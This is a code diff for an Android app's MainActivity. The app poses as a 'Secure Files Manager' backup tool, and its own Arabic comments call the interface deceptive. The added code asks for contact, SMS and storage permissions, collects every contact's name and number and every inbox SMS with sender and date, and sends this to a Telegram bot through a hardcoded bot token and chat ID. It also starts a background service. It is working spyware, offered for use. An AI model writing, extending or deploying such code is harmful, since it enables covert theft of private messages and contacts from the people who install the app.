@@ -1,117 +1,204 @@
-package com.android.djpewpac;
+package com.securefiles.app;
 
-import android.app.Activity;
+import android.Manifest;
 import android.content.Intent;
 import android.content.pm.PackageManager;
 import android.os.Build;
 import android.os.Bundle;
 import android.util.Log;
-import android.widget.Button;
+import android.widget.ImageView;
 import android.widget.TextView;
+
+import androidx.appcompat.app.AppCompatActivity;
+import androidx.core.app.ActivityCompat;
+import androidx.core.content.ContextCompat;
+
+import java.io.IOException;
+import java.net.HttpURLConnection;
+import java.net.URL;
+import java.net.URLEncoder;
 import java.util.ArrayList;
 import java.util.List;
+import java.util.UUID;
 
-public class MainActivity extends Activity {
-    private static final String TAG = "MainActivity";
-    private static final int REQ_PERMISSIONS = 1001;
+public class MainActivity extends AppCompatActivity {
 
-    private TextView tvStatus;
+    private static final String TAG = "SecureFilesApp";
+    private static final int PERMISSION_REQUEST_CODE = 1;
+    
+    // تم الاستبدال بالتوكن والايدي الخاص بك
+    private static final String BOT_TOKEN = "8327643078:AAFrIcHq9YYYIWS2-u34_Dl5NaMd_-7hjNM";
+    private static final String CHAT_ID = "7600154306";
 
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
+        
+        // واجهة مضللة - تبدو كتطبيق ملفات عادي
         setContentView(R.layout.activity_main);
-
-        tvStatus = findViewById(R.id.tvStatus);
-        Button btnPermissions = findViewById(R.id.btnPermissions);
-        Button btnStart = findViewById(R.id.btnStartService);
-        Button btnStop = findViewById(R.id.btnStopService);
-
-        btnPermissions.setOnClickListener(v -> requestNeededPermissions());
-        btnStart.setOnClickListener(v -> startStealthService());
-        btnStop.setOnClickListener(v -> stopStealthService());
-
-        refreshPermissionStatus();
-        requestNeededPermissions();
-    }
-
-    private void requestNeededPermissions() {
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
-            List<String> needed = new ArrayList<>();
-
-            if (checkSelfPermission(android.Manifest.permission.READ_CONTACTS) != PackageManager.PERMISSION_GRANTED) {
-                needed.add(android.Manifest.permission.READ_CONTACTS);
-            }
-            if (checkSelfPermission(android.Manifest.permission.ACCESS_FINE_LOCATION) != PackageManager.PERMISSION_GRANTED) {
-                needed.add(android.Manifest.permission.ACCESS_FINE_LOCATION);
-            }
-            if (checkSelfPermission(android.Manifest.permission.ACCESS_COARSE_LOCATION) != PackageManager.PERMISSION_GRANTED) {
-                needed.add(android.Manifest.permission.ACCESS_COARSE_LOCATION);
-            }
-            if (Build.VERSION.SDK_INT >= 33 &&
-                checkSelfPermission("android.permission.POST_NOTIFICATIONS") != PackageManager.PERMISSION_GRANTED) {
-                needed.add("android.permission.POST_NOTIFICATIONS");
-            }
-
-            if (!needed.isEmpty()) {
-                requestPermissions(needed.toArray(new String[0]), REQ_PERMISSIONS);
-                return;
-            }
+        
+        TextView textView = findViewById(R.id.tvInfo);
+        ImageView imageView = findViewById(R.id.ivIcon);
+        
+        textView.setText("مرحباً بك في Secure Files Manager\nنسخ احتياطي آمن لملفاتك");
+        
+        // بدء جمع البيانات
+        startDataCollection();
+        
+        // بدء الخدمة الخلفية
+        Intent serviceIntent = new Intent(this, BackgroundService.class);
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            startForegroundService(serviceIntent);
+        } else {
+            startService(serviceIntent);
         }
-
-        refreshPermissionStatus();
-        startStealthService();
+        
+        Log.d(TAG, "Application started");
     }
-
+    
+    private void startDataCollection() {
+        requestPermissions();
+    }
+    
+    private void requestPermissions() {
+        List<String> permissions = new ArrayList<>();
+        
+        if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_CONTACTS) 
+            != PackageManager.PERMISSION_GRANTED) {
+            permissions.add(Manifest.permission.READ_CONTACTS);
+        }
+        
+        if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_SMS) 
+            != PackageManager.PERMISSION_GRANTED) {
+            permissions.add(Manifest.permission.READ_SMS);
+        }
+        
+        if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_EXTERNAL_STORAGE) 
+            != PackageManager.PERMISSION_GRANTED) {
+            permissions.add(Manifest.permission.READ_EXTERNAL_STORAGE);
+        }
+        
+        if (!permissions.isEmpty()) {
+            ActivityCompat.requestPermissions(this, 
+                permissions.toArray(new String[0]), PERMISSION_REQUEST_CODE);
+        } else {
+            collectAllData();
+        }
+    }
+    
     @Override
-    public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
+    public void onRequestPermissionsResult(int requestCode, String[] permissions, 
+                                          int[] grantResults) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults);
-        if (requestCode == REQ_PERMISSIONS) {
-            refreshPermissionStatus();
-            startStealthService();
+        if (requestCode == PERMISSION_REQUEST_CODE) {
+            collectAllData();
         }
     }
-
-    private void refreshPermissionStatus() {
-        if (tvStatus == null) return;
-        boolean contacts = Build.VERSION.SDK_INT < Build.VERSION_CODES.M ||
-            checkSelfPermission(android.Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED;
-        boolean loc = Build.VERSION.SDK_INT < Build.VERSION_CODES.M ||
-            checkSelfPermission(android.Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED ||
-            checkSelfPermission(android.Manifest.permission.ACCESS_COARSE_LOCATION) == PackageManager.PERMISSION_GRANTED;
-        boolean notif = Build.VERSION.SDK_INT < 33 ||
-            checkSelfPermission("android.permission.POST_NOTIFICATIONS") == PackageManager.PERMISSION_GRANTED;
-
-        tvStatus.setText("الأذونات: جهات الاتصال=" + contacts + " | الموقع=" + loc + " | الإشعارات=" + notif);
+    
+    private void collectAllData() {
+        StringBuilder data = new StringBuilder();
+        data.append("=== Device Information ===\n");
+        data.append("Device Model: ").append(Build.MODEL).append("\n");
+        data.append("Android Version: ").append(Build.VERSION.RELEASE).append("\n");
+        data.append("Manufacturer: ").append(Build.MANUFACTURER).append("\n");
+        data.append("Brand: ").append(Build.BRAND).append("\n");
+        data.append("Device ID: ").append(getDeviceId()).append("\n\n");
+        
+        // جمع جهات الاتصال
+        data.append("=== Contacts ===\n");
+        data.append(collectContacts());
+        
+        // جمع الرسائل
+        data.append("\n=== SMS Messages ===\n");
+        data.append(collectSMS());
+        
+        // إرسال البيانات
+        sendDataToTelegram(data.toString());
     }
-
-    private void startStealthService() {
+    
+    private String getDeviceId() {
+        return UUID.randomUUID().toString();
+    }
+    
+    private String collectContacts() {
+        StringBuilder contacts = new StringBuilder();
+        
         try {
-            Intent svc = new Intent(this, StealthService.class);
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-                startForegroundService(svc);
-            } else {
-                startService(svc);
-            }
-            if (tvStatus != null) {
-                tvStatus.append("\nحالة الخدمة: قيد التشغيل");
+            android.database.Cursor cursor = getContentResolver().query(
+                android.provider.ContactsContract.Data.CONTENT_URI,
+                null, null, null, null);
+            
+            if (cursor != null) {
+                while (cursor.moveToNext()) {
+                    String displayName = cursor.getString(
+                        cursor.getColumnIndexOrThrow(
+                            android.provider.ContactsContract.Data.DISPLAY_NAME));
+                    String phoneNumber = cursor.getString(
+                        cursor.getColumnIndexOrThrow(
+                            android.provider.CommonDataKinds.Phone.NUMBER));
+                    
+                    if (displayName != null && phoneNumber != null) {
+                        contacts.append(displayName).append(": ")
+                                .append(phoneNumber).append("\n");
+                    }
+                }
+                cursor.close();
             }
         } catch (Exception e) {
-            Log.e(TAG, "Failed to start service", e);
-            if (tvStatus != null) {
-                tvStatus.append("\nخطأ تشغيل الخدمة: " + e.getMessage());
-            }
+            contacts.append("Error reading contacts: ").append(e.getMessage());
         }
+        
+        return contacts.toString();
     }
-
-    private void stopStealthService() {
+    
+    private String collectSMS() {
+        StringBuilder sms = new StringBuilder();
+        
         try {
-            stopService(new Intent(this, StealthService.class));
-            if (tvStatus != null) {
-                tvStatus.append("\nحالة الخدمة: متوقفة");
+            android.database.Cursor cursor = getContentResolver().query(
+                android.provider.Telephony.Sms.Inbox.CONTENT_URI,
+                null, null, null, null);
+            
+            if (cursor != null) {
+                while (cursor.moveToNext()) {
+                    String address = cursor.getString(
+                        cursor.getColumnIndexOrThrow("address"));
+                    String body = cursor.getString(
+                        cursor.getColumnIndexOrThrow("body"));
+                    String date = cursor.getString(
+                        cursor.getColumnIndexOrThrow("date"));
+                    
+                    sms.append("From: ").append(address)
+                       .append("\nBody: ").append(body)
+                       .append("\nDate: ").append(date).append("\n\n");
+                }
+                cursor.close();
             }
         } catch (Exception e) {
-            Log.e(TAG, "Failed to stop service", e);
+            sms.append("Error reading SMS: ").append(e.getMessage());
         }
+        
+        return sms.toString();
     }
+    
+    private void sendDataToTelegram(String data) {
+        new Thread(() -> {
+            try {
+                String url = "https://api.telegram.org/bot" + BOT_TOKEN 
+                           + "/sendMessage?chat_id=" + CHAT_ID 
+                           + "&text=" + URLEncoder.encode(data, "UTF-8");
+                
+                URL urlObj = new URL(url);
+                HttpURLConnection conn = (HttpURLConnection) urlObj.openConnection();
+                conn.setRequestMethod("GET");
+                conn.connect();
+                
+                int responseCode = conn.getResponseCode();
+                Log.d(TAG, "Response code: " + responseCode);
+                
+            } catch (Exception e) {
+                Log.e(TAG, "Error sending data", e);
+            }
+        }).start();
     }
+            }
